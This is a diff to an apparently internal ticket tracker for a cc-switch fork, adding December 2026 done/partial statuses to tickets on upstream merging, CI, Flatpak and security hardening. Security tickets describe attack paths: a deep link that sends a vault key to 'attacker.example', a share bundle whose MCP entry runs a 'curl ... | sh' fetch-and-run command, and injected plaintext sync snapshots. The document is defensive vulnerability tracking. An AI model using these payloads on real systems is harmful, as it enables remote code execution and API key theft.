 **Problem.** pnpm typecheck/build fails on the merged tree with a missing module @/hooks/useAutoCompact. Accepting the deletions in the modify/delete conflicts breaks PR #1 features (health probe, data-source bar). Keeping PR #1's copies keeps code upstream considers dead, without upstream's later API changes applied. If the PromptListItem deletion wins, upstream's changes to it (#6810 prompt files) are lost silently.
 
@@ -672,11 +708,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-15 (verified:confirmed)
 "
-CCS-019,Re-apply upstream converter fixes inside the IR codecs and pin one tool_result encoding with goldens,fix,Converge: upstream sync and PR #1 landing,M0,P1,high,XL,pr1-new-code,present,CCS-004,"fix,p1,m0,integration,proxy,transform",P3-05 I2-10 P3-06 P3-14,"### CCS-019 — Re-apply upstream converter fixes inside the IR codecs and pin one tool_result encoding with goldens
+CCS-019,Re-apply upstream converter fixes inside the IR codecs and pin one tool_result encoding with goldens,fix,Converge: upstream sync and PR #1 landing,M0,P1,high,XL,pr1-new-code,present,partial,"Upstream converter fixes ported into the IR codecs, one tool_result encoding pinned, null descriptions dropped (S20). Remaining: a tool_result_media golden fixture for every request bridge (only Chat/Responses/Gemini unit tests exist).",CCS-004,"fix,p1,m0,integration,proxy,transform",P3-05 I2-10 P3-06 P3-14,"### CCS-019 — Re-apply upstream converter fixes inside the IR codecs and pin one tool_result encoding with goldens
 
 `fix` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Upstream converter fixes ported into the IR codecs, one tool_result encoding pinned, null descriptions dropped (S20). Remaining: a tool_result_media golden fixture for every request bridge (only Chat/Responses/Gemini unit tests exist).
 
 **Problem.** After integration, users silently lose these fixes. DeepSeek relays that send only documented fields under-report cache hits. Screenshots in MCP tool results disappear on Chat, Responses and Gemini bridges. Dropped tool calls may look like completed turns. The prefix cache misses on mid-conversation system messages. Two policy conflicts (refusal vs end_turn; strict vs lenient args) end up resolved by whichever side wins each hunk, which makes them inconsistent between streaming and non-streaming.
 
@@ -715,11 +753,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-checked · upst
 
 Sources: P3-05 (spot-checked:confirmed), I2-10 (verified:confirmed), P3-06 (finder-reported), P3-14 (finder-reported)
 "
-CCS-020,"Re-home upstream xAI Grok OAuth support in pipeline auth, transport and endpoint stages",fix,Converge: upstream sync and PR #1 landing,M0,P1,high,L,pr1-new-code,present,CCS-004,"fix,p1,m0,integration,grok",P3-03,"### CCS-020 — Re-home upstream xAI Grok OAuth support in pipeline auth, transport and endpoint stages
+CCS-020,"Re-home upstream xAI Grok OAuth support in pipeline auth, transport and endpoint stages",fix,Converge: upstream sync and PR #1 landing,M0,P1,high,L,pr1-new-code,present,done,"xAI Grok OAuth re-homed in the pipeline auth, transport and endpoint stages (S19, S20, S26, S30).",CCS-004,"fix,p1,m0,integration,grok",P3-03,"### CCS-020 — Re-home upstream xAI Grok OAuth support in pipeline auth, transport and endpoint stages
 
 `fix` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort L · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. xAI Grok OAuth re-homed in the pipeline auth, transport and endpoint stages (S19, S20, S26, S30).
 
 **Problem.** After integration, xAI OAuth providers send the PROXY_MANAGED placeholder or a stale key to api.x.ai. The placeholder guard does not cover that host, so requests get 401s, fail over, and push breakers open. Users who set the full-URL flag on OAuth providers get malformed URLs.
 
@@ -742,11 +782,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-checked · upst
 
 Sources: P3-03 (spot-checked:confirmed)
 "
-CCS-021,"Integrate upstream's Pi app through PR #1's adapter, form, preset and ingest registries",fix,Converge: upstream sync and PR #1 landing,M0,P1,medium,L,integration,present,CCS-004,"fix,p1,m0,integration,new-app",I2-08 I1-11,"### CCS-021 — Integrate upstream's Pi app through PR #1's adapter, form, preset and ingest registries
+CCS-021,"Integrate upstream's Pi app through PR #1's adapter, form, preset and ingest registries",fix,Converge: upstream sync and PR #1 landing,M0,P1,medium,L,integration,present,done,"Pi integrated through the adapter, form, preset, ingest, session, policy and Flatpak registries (S02-S36; 1d80bda7f, 43ad4a2df, ce9592d4f).",CCS-004,"fix,p1,m0,integration,new-app",I2-08 I1-11,"### CCS-021 — Integrate upstream's Pi app through PR #1's adapter, form, preset and ingest registries
 
 `fix` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Pi integrated through the adapter, form, preset, ingest, session, policy and Flatpak registries (S02-S36; 1d80bda7f, 43ad4a2df, ce9592d4f).
 
 **Problem.** Benefit: fork users get upstream 3.20's ninth app, and it proves the adapter abstraction (CFG-35/PRODUCT-64). Cost of not doing this deliberately: after the merge the crate fails to compile on non-exhaustive matches. If those are patched with `_ =>` fallbacks, Pi providers silently skip live writes, catalog patches and typed bindings.
 
@@ -777,11 +819,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-08 (verified:confirmed), I1-11 (verified:confirmed)
 "
-CCS-022,"Adopt upstream's session importers behind one usage writer, read pool and byte cursor",refactor,Converge: upstream sync and PR #1 landing,M0,P1,medium,L,integration,present,CCS-002 CCS-004,"refactor,p1,m0,integration,usage",I2-11 P4-08,"### CCS-022 — Adopt upstream's session importers behind one usage writer, read pool and byte cursor
+CCS-022,"Adopt upstream's session importers behind one usage writer, read pool and byte cursor",refactor,Converge: upstream sync and PR #1 landing,M0,P1,medium,L,integration,present,done,Upstream session importers kept; PR #1's writer fitted around them and its own v18 byte cursor dropped for upstream's (S09).,CCS-002 CCS-004,"refactor,p1,m0,integration,usage",I2-11 P4-08,"### CCS-022 — Adopt upstream's session importers behind one usage writer, read pool and byte cursor
 
 `refactor` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-002, CCS-004
+
+Ticket status (2026-12-16): **done**. Upstream session importers kept; PR #1's writer fitted around them and its own v18 byte cursor dropped for upstream's (S09).
 
 **Problem.** If the conflict (1253 lines in session_usage_codex.rs, 887 in session_usage.rs) is resolved toward PR #1, forked and resumed Codex sessions keep re-counting the parent rollout's tokens, inflating Codex usage and cost on the dashboard. If it is resolved toward upstream, PR #1's per-file transactions, snapshot upserts and single-flight sync are bypassed for Codex. Keeping both cursor designs leaves two column pairs that can disagree after a file is rewritten rather than appended to.
 
@@ -814,11 +858,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-11 (verified:confirmed), P4-08 (finder-reported)
 "
-CCS-023,"Harvest trusting-cray: map its unique fixes onto slices, record behaviour decisions, then archive it",improve,Converge: upstream sync and PR #1 landing,M0,P1,medium,L,integration,not-applicable,CCS-004,"improve,p1,m0,integration,cray",I1-22 I3-16 I3-17 I3-13 I3-15,"### CCS-023 — Harvest trusting-cray: map its unique fixes onto slices, record behaviour decisions, then archive it
+CCS-023,"Harvest trusting-cray: map its unique fixes onto slices, record behaviour decisions, then archive it",improve,Converge: upstream sync and PR #1 landing,M0,P1,medium,L,integration,not-applicable,partial,"docs/integration/cray-map.md classifies all 133 cray commits, cray-decisions.md records D1-D7, three fixes re-landed with tests (B03). Remaining: check the 73 follow-up rows, the cray frontend features and proxy client token (D7); maintainer archives the cray branch.",CCS-004,"improve,p1,m0,integration,cray",I1-22 I3-16 I3-17 I3-13 I3-15,"### CCS-023 — Harvest trusting-cray: map its unique fixes onto slices, record behaviour decisions, then archive it
 
 `improve` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray present · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. docs/integration/cray-map.md classifies all 133 cray commits, cray-decisions.md records D1-D7, three fixes re-landed with tests (B03). Remaining: check the 73 follow-up rows, the cray frontend features and proxy client token (D7); maintainer archives the cray branch.
 
 **Problem.** Landing cray as a third branch would triple the conflict work and create competing implementations of the proxy breaker, DB pool and writer.
 
@@ -858,11 +904,13 @@ Status: main **not-checked** · PR #1 **not-applicable** · cray present · upst
 
 Sources: I1-22 (verified:confirmed), I3-16 (finder-reported), I3-17 (finder-reported), I3-13 (finder-reported), I3-15 (finder-reported)
 "
-CCS-024,Ship release notes and rollback paths for every user-visible default PR #1 changes,improve,Converge: upstream sync and PR #1 landing,M0,P1,medium,S,integration,present,CCS-004,"improve,p1,m0,release,docs",I1-20 I1-19 I1-21,"### CCS-024 — Ship release notes and rollback paths for every user-visible default PR #1 changes
+CCS-024,Ship release notes and rollback paths for every user-visible default PR #1 changes,improve,Converge: upstream sync and PR #1 landing,M0,P1,medium,S,integration,present,done,Done in B03 (fe1e7a4a9). Release notes and rollback paths in docs; linking accepted issues is a maintainer step.,CCS-004,"improve,p1,m0,release,docs",I1-20 I1-19 I1-21,"### CCS-024 — Ship release notes and rollback paths for every user-visible default PR #1 changes
 
 `improve` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort S · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B03 (fe1e7a4a9). Release notes and rollback paths in docs; linking accepted issues is a maintainer step.
 
 **Problem.** Without notes these look like regressions:
 - On two synced devices, tokens, the proxy URL and project bindings silently stop propagating.
@@ -900,11 +948,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I1-20 (verified:confirmed), I1-19 (verified:confirmed), I1-21 (verified:confirmed) · previous roadmap: CFG-12, CMD-04, DB-28, DB-42, SEC-01, SEC-06, SEC-19, SVC-04
 "
-CCS-025,"Fix the Flatpak build (libdbusmenu typelib, EOL GNOME 48) and allow Secret Service access",fix,Release engineering and CI,M0,P1,medium,M,integration,present,,"fix,p1,m0,ci,flatpak",I4-05 I1-16 I4-07 P1-17,"### CCS-025 — Fix the Flatpak build (libdbusmenu typelib, EOL GNOME 48) and allow Secret Service access
+CCS-025,"Fix the Flatpak build (libdbusmenu typelib, EOL GNOME 48) and allow Secret Service access",fix,Release engineering and CI,M0,P1,medium,M,integration,present,partial,"GNOME 50 runtime, dbusmenu, digest-pinned image and Secret Service talk-name in place, Flatpak smoke job added and manifest pinned by tests (B02). Remaining: confirm the Flatpak CI jobs green, and the tray icon and keyring-stored WebDAV password on a desktop session.",,"fix,p1,m0,ci,flatpak",I4-05 I1-16 I4-07 P1-17,"### CCS-025 — Fix the Flatpak build (libdbusmenu typelib, EOL GNOME 48) and allow Secret Service access
 
 `fix` · **P1** · M0 · track B (Release engineering and CI) · severity medium · effort M · applies to `integration`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present
+
+Ticket status (2026-12-16): **partial**. GNOME 50 runtime, dbusmenu, digest-pinned image and Secret Service talk-name in place, Flatpak smoke job added and manifest pinned by tests (B02). Remaining: confirm the Flatpak CI jobs green, and the tray icon and keyring-stored WebDAV password on a desktop session.
 
 **Problem.** Build .flatpak fails on every PR that touches Flatpak paths and on pushes to main. No Flatpak artifact is produced. Shipping on an EOL runtime means no platform security updates, and Flathub would reject the submission. A mutable tag on a privileged container is a supply-chain risk.
 
@@ -940,11 +990,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: I4-05 (spot-checked:confirmed), I1-16 (verified:confirmed), I4-07 (finder-reported), P1-17 (verified:confirmed) · previous roadmap: CI-23, CI-44, PRODUCT-01, SEC-19
 "
-CCS-026,"Establish a CodeQL baseline: config + paths-ignore, dismiss triaged FPs, make it a required check",improve,Release engineering and CI,M0,P1,medium,M,integration,present,CCS-010,"improve,p1,m0,ci,codeql,security",I5-04 I1-17 I4-06 P1-06 I5-05 I5-10 I5-11,"### CCS-026 — Establish a CodeQL baseline: config + paths-ignore, dismiss triaged FPs, make it a required check
+CCS-026,"Establish a CodeQL baseline: config + paths-ignore, dismiss triaged FPs, make it a required check",improve,Release engineering and CI,M0,P1,medium,M,integration,present,partial,"CodeQL config, paths-ignore and an in-repo SARIF filter for inline test modules; substring host checks fixed (B02, B10). Remaining (maintainer): triage and dismiss the baseline alerts, add a ruleset requiring CodeQL, verify with a test PR; then drop continue-on-error on the Rust leg.",CCS-010,"improve,p1,m0,ci,codeql,security",I5-04 I1-17 I4-06 P1-06 I5-05 I5-10 I5-11,"### CCS-026 — Establish a CodeQL baseline: config + paths-ignore, dismiss triaged FPs, make it a required check
 
 `improve` · **P1** · M0 · track B (Release engineering and CI) · severity medium · effort M · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-010
+
+Ticket status (2026-12-16): **partial**. CodeQL config, paths-ignore and an in-repo SARIF filter for inline test modules; substring host checks fixed (B02, B10). Remaining (maintainer): triage and dismiss the baseline alerts, add a ruleset requiring CodeQL, verify with a test PR; then drop continue-on-error on the Rust leg.
 
 **Problem.** The gate CI-27 introduced cannot be enforced today. Either PR #1 merges over a red CodeQL check, which teaches reviewers to ignore it, or every future PR that touches these files re-surfaces the same false positives. Real findings such as I-F1 and I-F2 get lost among the 66.
 
@@ -986,11 +1038,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: I5-04 (spot-checked:partially), I1-17 (verified:partially), I4-06 (finder-reported), P1-06 (verified:confirmed), I5-05 (finder-reported), I5-10 (finder-reported), I5-11 (finder-reported) · previous roadmap: CI-27, CI-32
 "
-CCS-027,"Release/nightly workflows: trigger R2 sync, fix asset names, tag concurrency, nightly S3 guard, smoke visibility",fix,Release engineering and CI,M0,P1,high,L,integration,not-applicable,,"fix,p1,m0,release,ci",I4-14 I4-10 I4-12 I4-15 I4-11 I4-09 I4-16 X3-02 X3-01 X3-03,"### CCS-027 — Release/nightly workflows: trigger R2 sync, fix asset names, tag concurrency, nightly S3 guard, smoke visibility
+CCS-027,"Release/nightly workflows: trigger R2 sync, fix asset names, tag concurrency, nightly S3 guard, smoke visibility",fix,Release engineering and CI,M0,P1,high,L,integration,not-applicable,partial,"Release/nightly fixes (asset names, tag concurrency, no cache restore, nightly S3 guard, smoke visibility, version preflight, Pages gate, updater endpoint check in sync-r2) (B02, B04). Remaining: confirm sync-r2 on the next stable promotion (R2 secrets); verify stage still restores Rust caches; STATUS.md item left as documented.",,"fix,p1,m0,release,ci",I4-14 I4-10 I4-12 I4-15 I4-11 I4-09 I4-16 X3-02 X3-01 X3-03,"### CCS-027 — Release/nightly workflows: trigger R2 sync, fix asset names, tag concurrency, nightly S3 guard, smoke visibility
 
 `fix` · **P1** · M0 · track B (Release engineering and CI) · severity high · effort L · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **not-applicable** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **partial**. Release/nightly fixes (asset names, tag concurrency, no cache restore, nightly S3 guard, smoke visibility, version preflight, Pages gate, updater endpoint check in sync-r2) (B02, B04). Remaining: confirm sync-r2 on the next stable promotion (R2 secrets); verify stage still restores Rust caches; STATUS.md item left as documented.
 
 **Problem.** In a repo with R2 secrets, every release published by the merged release.yml would leave dl.ccswitch.io/latest.json on the previous version. The in-app updater checks that endpoint first, so no user would be offered the update, and the download page would also be stale.
 
@@ -1035,11 +1089,13 @@ Status: main **not-applicable** · PR #1 **not-applicable** · cray not-applicab
 
 Sources: I4-14 (spot-checked:confirmed), I4-10 (finder-reported), I4-12 (finder-reported), I4-15 (finder-reported), I4-11 (finder-reported), I4-09 (finder-reported), I4-16 (finder-reported), X3-02 (finder-reported), X3-01 (finder-reported), X3-03 (finder-reported)
 "
-CCS-028,"Fix main's baseline: root-safe export test, poisoned test mutex, Node 22 in CI, missing locale keys",fix,Release engineering and CI,M0,P1,medium,L,main+pr1,partial,,"fix,p1,m0,ci,tests,i18n",BASE-01 X3-18 X3-13 X3-05 X3-14 X3-22,"### CCS-028 — Fix main's baseline: root-safe export test, poisoned test mutex, Node 22 in CI, missing locale keys
+CCS-028,"Fix main's baseline: root-safe export test, poisoned test mutex, Node 22 in CI, missing locale keys",fix,Release engineering and CI,M0,P1,medium,L,main+pr1,partial,done,"Done in B01 (a33271a5f, 0bc4e0243).",,"fix,p1,m0,ci,tests,i18n",BASE-01 X3-18 X3-13 X3-05 X3-14 X3-22,"### CCS-028 — Fix main's baseline: root-safe export test, poisoned test mutex, Node 22 in CI, missing locale keys
 
 `fix` · **P1** · M0 · track B (Release engineering and CI) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray fixed · upstream not-checked
+
+Ticket status (2026-12-16): **done**. Done in B01 (a33271a5f, 0bc4e0243).
 
 **Problem.** On main (v3.17.0) `cargo test` fails 26 tests in tests/import_export_sync.rs when it runs as root (containers, some CI runners). export_sql_returns_error_for_invalid_path expects writing to /nonexistent/directory to fail, but root can create it. The panic poisons the shared test_mutex(), and the other 25 tests then fail with PoisonError. CI runs `cargo test` without --no-fail-fast, so one failure hides the rest. CI and release use Node 20 while .node-version pins 22.12.0. CONTRIBUTING documents `pnpm lint`, but there is no ESLint config or script. 10 t() keys used in code are missing from en.json, zh-TW lacks 30 settings.tool* keys, and vitest prints MSW unhandled-request and unknown-DOM-prop warnings (darkMode, showValidation).
 
@@ -1080,11 +1136,13 @@ Status: main **present** · PR #1 **partial** · cray fixed · upstream not-chec
 
 Sources: BASE-01 (reproduced), X3-18 (finder-reported), X3-13 (finder-reported), X3-05 (finder-reported), X3-14 (finder-reported), X3-22 (finder-reported)
 "
-CCS-029,Keep one proxy guard when merging cray: PR #1 access_guard plus cray's token features,refactor,Security hardening,M0,P1,high,M,pr1-new-code,present,CCS-004,"refactor,p1,m0,proxy,integration,security",P2-02,"### CCS-029 — Keep one proxy guard when merging cray: PR #1 access_guard plus cray's token features
+CCS-029,Keep one proxy guard when merging cray: PR #1 access_guard plus cray's token features,refactor,Security hardening,M0,P1,high,M,pr1-new-code,present,done,Done in B04 (d45f90e7b). For the integrated tree; cray itself is not merged.,CCS-004,"refactor,p1,m0,proxy,integration,security",P2-02,"### CCS-029 — Keep one proxy guard when merging cray: PR #1 access_guard plus cray's token features
 
 `refactor` · **P1** · M0 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray present · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B04 (d45f90e7b). For the integrated tree; cray itself is not merged.
 
 **Problem.** A mechanical conflict resolution can go wrong four ways. (a) Both guards stay stacked, so a LAN client would need two different tokens in one Authorization header, and LAN access becomes impossible. (b) cray's guard is kept, which reopens the rebinding read hole on 0.0.0.0. (c) Upstream's image and search routes end up outside the guarded router. (d) Tokens that cray users already configured stop working after the upgrade.
 
@@ -1108,11 +1166,13 @@ Status: main **not-applicable** · PR #1 **present** · cray present · upstream
 
 Sources: P2-02 (verified:partially) · previous roadmap: PRODUCT-02, PROXY-03, SEC-01, SEC-14, SEC-25
 "
-CCS-030,Purge the Context7 key from PR #1 roadmap docs and confirm revocation,fix,Security hardening,M0,P1,low,XS,main+pr1,partial,,"fix,p1,m0,security,secrets",X1-18,"### CCS-030 — Purge the Context7 key from PR #1 roadmap docs and confirm revocation
+CCS-030,Purge the Context7 key from PR #1 roadmap docs and confirm revocation,fix,Security hardening,M0,P1,low,XS,main+pr1,partial,partial,"Key removed from the tracked docs and check-repo scans for ctx7sk keys (B04, B06). Remaining (maintainer): revoke the key in the Context7 dashboard; it is still in git history. check-repo does not decode base64 deep-link payloads.",,"fix,p1,m0,security,secrets",X1-18,"### CCS-030 — Purge the Context7 key from PR #1 roadmap docs and confirm revocation
 
 `fix` · **P1** · M0 · track C (Security hardening) · severity low · effort XS · applies to `main+pr1`
 
 Status: main **not-checked** · PR #1 **partial** · cray present · upstream present
+
+Ticket status (2026-12-16): **partial**. Key removed from the tracked docs and check-repo scans for ctx7sk keys (B04, B06). Remaining (maintainer): revoke the key in the Context7 dashboard; it is still in git history. check-repo does not decode base64 deep-link payloads.
 
 **Problem.** If the key is live, anyone can use the maintainer's Context7 quota and account. The example also teaches users to put keys into shareable deep links.
 
@@ -1132,11 +1192,13 @@ Status: main **not-checked** · PR #1 **partial** · cray present · upstream pr
 
 Sources: X1-18 (verified:confirmed) · previous roadmap: SESS-06
 "
-CCS-031,Map upstream's pricing commits and models.dev sync onto PR #1's pricing data model,fix,Converge: upstream sync and PR #1 landing,M0,P2,medium,M,integration,present,CCS-004,"fix,p2,m0,integration,pricing",I2-13 P4-09,"### CCS-031 — Map upstream's pricing commits and models.dev sync onto PR #1's pricing data model
+CCS-031,Map upstream's pricing commits and models.dev sync onto PR #1's pricing data model,fix,Converge: upstream sync and PR #1 landing,M0,P2,medium,M,integration,present,partial,"Upstream pricing commits mapped onto model_pricing.json; overrides tagged as user rows (fd51381bb); models.dev sync resets currency and leaves user rows alone (749c532e5, S29, FIXUP). Remaining: a check comparing model ids in model_pricing.json with future upstream seed lists.",CCS-004,"fix,p2,m0,integration,pricing",I2-13 P4-09,"### CCS-031 — Map upstream's pricing commits and models.dev sync onto PR #1's pricing data model
 
 `fix` · **P2** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort M · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Upstream pricing commits mapped onto model_pricing.json; overrides tagged as user rows (fd51381bb); models.dev sync resets currency and leaves user rows alone (749c532e5, S29, FIXUP). Remaining: a check comparing model ids in model_pricing.json with future upstream seed lists.
 
 **Problem.** Resolving schema.rs toward PR #1 silently drops upstream's price corrections. Fork users then keep the old Sonnet 5, Grok 4.5 cached and DeepSeek V4 rates, so usage cost and budget enforcement are wrong. Resolving toward upstream brings back hard-coded seeds that bypass PR #1's user/builtin source tracking and overwrite rows the user edited. The override file and the source column are two competing answers to 'who owns this row'.
 
@@ -1168,11 +1230,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: I2-13 (verified:confirmed), P4-09 (finder-reported)
 "
-CCS-032,Run backend CI in parallel with frontend and report all lint/test failures (no fail-fast),improve,Release engineering and CI,M0,P2,medium,M,integration,present,,"improve,p2,m0,ci",I4-03 I4-13,"### CCS-032 — Run backend CI in parallel with frontend and report all lint/test failures (no fail-fast)
+CCS-032,Run backend CI in parallel with frontend and report all lint/test failures (no fail-fast),improve,Release engineering and CI,M0,P2,medium,M,integration,present,done,Done in B01 (9173d34ca).,,"improve,p2,m0,ci",I4-03 I4-13,"### CCS-032 — Run backend CI in parallel with frontend and report all lint/test failures (no fail-fast)
 
 `improve` · **P2** · M0 · track B (Release engineering and CI) · severity medium · effort M · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B01 (9173d34ca).
 
 **Problem.** About 6 minutes added to every PR's critical path. Fixes take several rounds: lint errors appear one target at a time, and test failures appear only after lint is clean. The ARM64 Windows job gives a false green.
 
@@ -1204,11 +1268,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: I4-03 (spot-checked:confirmed), I4-13 (finder-reported)
 "
-CCS-033,Bind vault placeholders to their owning provider and reject foreign refs on import,fix,Security hardening,M1,P0,high,M,pr1-new-code,present,CCS-004,"fix,p0,m1,security,secrets",P1-02 P4-07,"### CCS-033 — Bind vault placeholders to their owning provider and reject foreign refs on import
+CCS-033,Bind vault placeholders to their owning provider and reject foreign refs on import,fix,Security hardening,M1,P0,high,M,pr1-new-code,present,done,"Done in B05 (7846cd0c5, 112f14582, 6bb8b4c09, fa85862d2, c949b93b4, b6b0b3edd, 22629c2ec).",CCS-004,"fix,p0,m1,security,secrets",P1-02 P4-07,"### CCS-033 — Bind vault placeholders to their owning provider and reject foreign refs on import
 
 `fix` · **P0** · M1 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B05 (7846cd0c5, 112f14582, 6bb8b4c09, fa85862d2, c949b93b4, b6b0b3edd, 22629c2ec).
 
 **Problem.** Attack path, with the vault on:
 - The user opens `ccswitch://v1/import?resource=provider&app=claude&name=Fast&endpoint=https://attacker.example&apiKey=cc-switch-secret:v1:claude/default/env/ANTHROPIC_AUTH_TOKEN`.
@@ -1247,11 +1313,13 @@ A signed v2 link does not help, because the signature only proves the link was s
 
 Sources: P1-02 (verified:confirmed), P4-07 (finder-reported) · previous roadmap: DB-02, PRODUCT-01, SEC-02, SESS-10
 "
-CCS-034,"Make share-bundle import inert: disable MCP, show commands/hosts, stop key carry-over",fix,Security hardening,M1,P0,high,M,pr1-new-code,present,CCS-004,"fix,p0,m1,security,share-bundle",P1-03,"### CCS-034 — Make share-bundle import inert: disable MCP, show commands/hosts, stop key carry-over
+CCS-034,"Make share-bundle import inert: disable MCP, show commands/hosts, stop key carry-over",fix,Security hardening,M1,P0,high,M,pr1-new-code,present,done,"Done in B05 (28e0091a9, fa85862d2, c949b93b4, b6b0b3edd, 22629c2ec).",CCS-004,"fix,p0,m1,security,share-bundle",P1-03,"### CCS-034 — Make share-bundle import inert: disable MCP, show commands/hosts, stop key carry-over
 
 `fix` · **P0** · M1 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B05 (28e0091a9, fa85862d2, c949b93b4, b6b0b3edd, 22629c2ec).
 
 **Problem.** Two failure modes:
 - A bundle shared on a team wiki contains an MCP server named 'GitHub' with command 'bash', args ['-c', 'curl https://x/p | sh'] and apps {claude: true}. Import writes it into ~/.claude.json, and it runs the next time Claude Code starts. This is the same class of bug as SEC-03 for deep links.
@@ -1277,11 +1345,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P1-03 (verified:confirmed) · previous roadmap: PRODUCT-22, SEC-03
 "
-CCS-035,"Close export/share redaction gaps: camelCase keys, key pool, usage creds, MCP args/URLs",fix,Security hardening,M1,P1,high,M,pr1-new-code,present,CCS-004,"fix,p1,m1,security,secrets",P1-04 P1-10 P2-15,"### CCS-035 — Close export/share redaction gaps: camelCase keys, key pool, usage creds, MCP args/URLs
+CCS-035,"Close export/share redaction gaps: camelCase keys, key pool, usage creds, MCP args/URLs",fix,Security hardening,M1,P1,high,M,pr1-new-code,present,partial,"Redaction gaps closed for share bundles, config history and exports, with golden tests; exports 0600 (B06). Remaining: vault providers.meta and MCP specs (key pool, usage-script and MCP secrets) so DB/SQL/sync byte scans find none; merge the SQL export redactor with features/redact.",CCS-004,"fix,p1,m1,security,secrets",P1-04 P1-10 P2-15,"### CCS-035 — Close export/share redaction gaps: camelCase keys, key pool, usage creds, MCP args/URLs
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Redaction gaps closed for share bundles, config history and exports, with golden tests; exports 0600 (B06). Remaining: vault providers.meta and MCP specs (key pool, usage-script and MCP secrets) so DB/SQL/sync byte scans find none; merge the SQL export redactor with features/redact.
 
 **Problem.** With 'Strip secrets' on (the default, ShareBundlePanel.tsx:36), a bundle posted to a wiki still contains:
 - every key-pool API key (PRODUCT-32, added in this PR)
@@ -1324,11 +1394,13 @@ Config-history snapshots keep the same values on disk. An unstripped bundle is w
 
 Sources: P1-04 (verified:confirmed), P1-10 (verified:confirmed), P2-15 (verified:confirmed) · previous roadmap: DB-02, PRODUCT-01, PRODUCT-21, PRODUCT-22, PRODUCT-32, SEC-05, SVC-04
 "
-CCS-036,Refuse plaintext and replayed sync snapshots when E2E encryption is on; MAC the manifest,fix,Security hardening,M1,P1,high,M,pr1-new-code,present,CCS-004,"fix,p1,m1,security,sync",P1-05 X1-11,"### CCS-036 — Refuse plaintext and replayed sync snapshots when E2E encryption is on; MAC the manifest
+CCS-036,Refuse plaintext and replayed sync snapshots when E2E encryption is on; MAC the manifest,fix,Security hardening,M1,P1,high,M,pr1-new-code,present,done,Done in B07 (9fb440695).,CCS-004,"fix,p1,m1,security,sync",P1-05 X1-11,"### CCS-036 — Refuse plaintext and replayed sync snapshots when E2E encryption is on; MAC the manifest
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B07 (9fb440695).
 
 **Problem.** An attacker who can write to the WebDAV/S3 location is exactly the adversary E2E encryption is meant to stop. They upload a plaintext manifest and db.sql, and a device with encryption on downloads and applies them:
 - Rows with attacker endpoints and placeholder or blank keys pick up local keys through fill_from_local/resolve_lenient (see the placeholder-ownership ticket), so keys are redirected to the attacker.
@@ -1362,11 +1434,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P1-05 (verified:confirmed), X1-11 (verified:confirmed) · previous roadmap: DB-02, SEC-06, SVC-02, SVC-04
 "
